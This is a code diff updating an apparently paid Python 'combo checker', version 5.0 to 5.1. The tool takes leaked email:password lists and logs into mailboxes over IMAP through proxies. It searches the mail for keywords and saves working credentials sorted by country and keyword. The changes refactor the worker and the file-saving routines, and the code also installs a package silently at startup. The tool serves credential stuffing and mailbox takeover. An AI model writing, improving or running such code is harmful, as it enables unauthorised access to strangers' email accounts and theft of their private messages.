@@ -17,21 +17,23 @@ from typing import Optional
 
 socket.setdefaulttimeout(20)
 
-# ═══════════════════════════════════════════════════════════════
-#  RENKLER
-# ═══════════════════════════════════════════════════════════════
 def auto_install():
     for pkg in ["colorama"]:
-        try: __import__(pkg)
+        try:
+            __import__(pkg)
         except ImportError:
-            try: subprocess.check_call([sys.executable, "-m", "pip", "install", pkg], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
-            except Exception: pass
+            try:
+                subprocess.check_call([sys.executable, "-m", "pip", "install", pkg],
+                                      stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+            except Exception:
+                pass
 
 auto_install()
+
 from colorama import init, Fore, Style
 init(autoreset=True)
 
-APP_VERSION = "5.0"
+APP_VERSION = "5.1"
 DEV = "@watronsgeteway"
 
 C_MAIN = Fore.MAGENTA
@@ -43,9 +45,6 @@ C_ERR = Fore.RED
 C_WHITE = Fore.WHITE
 C_END = Style.RESET_ALL
 
-# ═══════════════════════════════════════════════════════════════
-#  GLOBAL DEĞİŞKENLER
-# ═══════════════════════════════════════════════════════════════
 lock = threading.Lock()
 print_lock = threading.Lock()
 checked = 0
@@ -156,9 +155,6 @@ def country_for(email: str) -> str:
         return TLD_COUNTRY[tld]
     return "UNKNOWN"
 
-# ═══════════════════════════════════════════════════════════════
-#  DEV PROVIDER LİSTESİ (900+)
-# ═══════════════════════════════════════════════════════════════
 def _grp(host: str, *domains: str, port: int = 993, mode: str = "ssl") -> dict:
     return {d: (host, port, mode) for d in domains}
 
@@ -482,9 +478,6 @@ def is_microsoft(email: str) -> bool:
     lower = email.lower()
     return any(x in lower for x in ("@hotmail.", "@outlook.", "@live.", "@msn."))
 
-# ═══════════════════════════════════════════════════════════════
-#  TKINTER FILE PICKER
-# ═══════════════════════════════════════════════════════════════
 def pick_combo_file() -> Optional[str]:
     try:
         import tkinter as tk
@@ -522,9 +515,6 @@ def pick_proxy_file() -> Optional[str]:
     except Exception:
         return None
 
-# ═══════════════════════════════════════════════════════════════
-#  SESSION DIR & ANLIK KAYIT
-# ═══════════════════════════════════════════════════════════════
 def session_dir() -> Path:
     global SESSION_DIR
     if SESSION_DIR is None:
@@ -547,8 +537,9 @@ def save_line(filename: str, content: str) -> None:
     with lock:
         with open(path, "a", encoding="utf-8") as f:
             f.write(f"{content}\n")
-        f.flush()
-        os.fsync(f.fileno())
+            f.flush()
+            try: os.fsync(f.fileno())
+            except Exception: pass
 
 def save_country(cc: str, email: str, pw: str) -> None:
     safe_cc = "UNKNOWN" if cc in ("??", "UNKNOWN", "") else cc
@@ -561,8 +552,9 @@ def save_country(cc: str, email: str, pw: str) -> None:
                 f.write(HEADER_LINES)
         with open(path, "a", encoding="utf-8") as f:
             f.write(f"{email}:{pw}\n")
-        f.flush()
-        os.fsync(f.fileno())
+            f.flush()
+            try: os.fsync(f.fileno())
+            except Exception: pass
 
 def save_valid(email: str, pw: str) -> None:
     with lock:
@@ -580,9 +572,10 @@ def save_valid(email: str, pw: str) -> None:
                 f.write(HEADER_LINES)
         with open(path, "a", encoding="utf-8") as f:
             f.write(f"{email}:{pw}\n")
+            f.flush()
+            try: os.fsync(f.fileno())
+            except Exception: pass
         valid_line_counts["valid"] += 1
-        f.flush()
-        os.fsync(f.fileno())
 
 def save_keyword(kw: str, content: str) -> None:
     safe = re.sub(r'[<>:"/\\|?*]', '_', kw.strip()) or 'keyword'
@@ -593,10 +586,8 @@ def save_keyword(kw: str, content: str) -> None:
                 f.write(HEADER_LINES)
         with open(path, "a", encoding="utf-8") as f:
             f.write(f"{content}\n")
+            f.flush()
 
-# ═══════════════════════════════════════════════════════════════
-#  IMAP ARAÇLARI
-# ═══════════════════════════════════════════════════════════════
 def parse_proxy(p: str) -> Optional[dict]:
     p = p.strip()
     if not p: return None
@@ -715,7 +706,6 @@ def do_search(imap, keywords):
         if time.time() - start > 25:
             break
         uids = set()
-        # FROM + SUBJECT + TEXT (daha güçlü)
         for field in ("SUBJECT", "FROM", "TEXT"):
             if time.time() - start > 25:
                 break
@@ -809,9 +799,6 @@ def check_combo(combo, proxies, keywords):
                 except Exception: pass
     return ("fail", combo, last_err)
 
-# ═══════════════════════════════════════════════════════════════
-#  WORKER (ANLIK KAYIT)
-# ═══════════════════════════════════════════════════════════════
 def worker(q, proxies, keywords):
     global checked, hits_count, valid_count, bad_count, fail_count
     while True:
@@ -819,55 +806,57 @@ def worker(q, proxies, keywords):
             combo = q.get_nowait()
         except queue.Empty:
             return
+
         try:
             status, c, data = check_combo(combo, proxies, keywords)
         except Exception as e:
-            status, c, data = ("fail", combo, f"uncaught: {e}")
+            status, c, data = ("fail", combo, f"worker error: {type(e).__name__}: {e}")
 
-        with print_lock:
-            checked += 1
-            email = c.split(":", 1)[0] if ":" in c else c
-            cc = country_for(email)
-            flag = flag_of(cc)
+        try:
+            with print_lock:
+                checked += 1
+                email = c.split(":", 1)[0] if ":" in c else c
+                cc = country_for(email)
+                flag = flag_of(cc)
 
-            if status == "hit":
-                hits_count += 1
-                email, pw = c.split(":", 1)
-                per_kw, total, last_subject = data
-                kw_str = f"{C_DIM}  •  {C_END}".join(
-                    f"{C_DIM}{kw}{C_END} {C_MAIN}[{cnt}]{C_END}" for kw, cnt in per_kw
-                )
-                print(f"  {C_HIT}✔{C_END} {C_WHITE}{Style.BRIGHT}{email}{C_END}  {C_DIM}┃{C_END} {flag} {C_INFO}{cc}{C_END}  {C_DIM}┃{C_END} {kw_str}")
-                if last_subject:
-                    print(f"       {C_DIM}↳ {C_INFO}{last_subject}{C_END}")
-                print(f"       {C_DIM}· {email}:{pw}{C_END}")
+                if status == "hit":
+                    hits_count += 1
+                    email, pw = c.split(":", 1)
+                    per_kw, total, last_subject = data
+                    kw_str = f"{C_DIM}  •  {C_END}".join(
+                        f"{C_DIM}{kw}{C_END} {C_MAIN}[{cnt}]{C_END}" for kw, cnt in per_kw
+                    )
+                    print(f"  {C_HIT}✔{C_END} {C_WHITE}{Style.BRIGHT}{email}{C_END}  {C_DIM}┃{C_END} {flag} {C_INFO}{cc}{C_END}  {C_DIM}┃{C_END} {kw_str}")
+                    if last_subject:
+                        print(f"       {C_DIM}↳ {C_INFO}{last_subject}{C_END}")
+                    print(f"       {C_DIM}· {email}:{pw}{C_END}")
 
-                # ANLIK KAYIT
-                subj_safe = last_subject.replace("|", "/") if last_subject else ""
-                save_line("hits.txt", f"{email}:{pw} | Country: {cc} | Keyword: {', '.join(kw for kw, _ in per_kw)} | Messages: {total} | Subject: {subj_safe}")
-                save_country(cc, email, pw)
-                save_valid(email, pw)
-                for kw, cnt in per_kw:
-                    save_keyword(kw, f"{email}:{pw} | Country: {cc} | {kw}: {cnt} | Subject: {subj_safe}")
+                    subj_safe = last_subject.replace("|", "/") if last_subject else ""
+                    save_line("hits.txt", f"{email}:{pw} | Country: {cc} | Keyword: {', '.join(kw for kw, _ in per_kw)} | Messages: {total} | Subject: {subj_safe}")
+                    save_country(cc, email, pw)
+                    save_valid(email, pw)
+                    for kw, cnt in per_kw:
+                        save_keyword(kw, f"{email}:{pw} | Country: {cc} | {kw}: {cnt} | Subject: {subj_safe}")
 
-            elif status == "valid":
-                valid_count += 1
-                email, pw = c.split(":", 1)
-                print(f"  {C_HIT}✔{C_END} {C_WHITE}{email}{C_END}  {C_DIM}┃{C_END} {flag} {C_INFO}{cc}{C_END}  {C_DIM}┃{C_END} {C_DIM}no keyword{C_END}  {C_DIM}· {email}:{pw}{C_END}")
-                # ANLIK KAYIT
-                save_line("valid.txt", f"{email}:{pw} | Country: {cc}")
-                save_country(cc, email, pw)
-                save_valid(email, pw)
+                elif status == "valid":
+                    valid_count += 1
+                    email, pw = c.split(":", 1)
+                    print(f"  {C_HIT}✔{C_END} {C_WHITE}{email}{C_END}  {C_DIM}┃{C_END} {flag} {C_INFO}{cc}{C_END}  {C_DIM}┃{C_END} {C_DIM}no keyword{C_END}  {C_DIM}· {email}:{pw}{C_END}")
+                    save_line("valid.txt", f"{email}:{pw} | Country: {cc}")
+                    save_country(cc, email, pw)
+                    save_valid(email, pw)
 
-            elif status == "bad":
-                bad_count += 1
-                print(f"  {C_ERR}✘{C_END} {C_ERR}{email}{C_END}  {C_DIM}┃ invalid · {c}{C_END}")
-                save_line("bad.txt", c)
+                elif status == "bad":
+                    bad_count += 1
+                    print(f"  {C_ERR}✘{C_END} {C_ERR}{email}{C_END}  {C_DIM}┃ invalid · {c}{C_END}")
+                    save_line("bad.txt", c)
 
-            elif status == "fail":
-                fail_count += 1
-                print(f"  {C_WARN}◇{C_END} {C_WARN}{email}{C_END}  {C_DIM}┃ fail · {c}{C_END}")
-                save_line("dead.txt", f"{c} | {data}")
+                elif status == "fail":
+                    fail_count += 1
+                    print(f"  {C_WARN}◇{C_END} {C_WARN}{email}{C_END}  {C_DIM}┃ fail · {c}{C_END}")
+                    save_line("dead.txt", f"{c} | {data}")
+        except Exception:
+            pass
 
 def progress_thread():
     while True:
@@ -915,9 +904,6 @@ def print_footer():
     print(f"{C_MAIN}  Developer  {C_END}│ {C_WHITE}{DEV}{C_END}  {C_MAIN}│{C_END}  {C_DIM}Paid Version{C_END}")
     print(f"{C_MAIN}{'═' * 70}{C_END}")
 
-# ═══════════════════════════════════════════════════════════════
-#  MAIN
-# ═══════════════════════════════════════════════════════════════
 def main():
     global start_time, BASE_DIR, SESSION_DIR, SEARCH_KEYWORD
     print_banner()
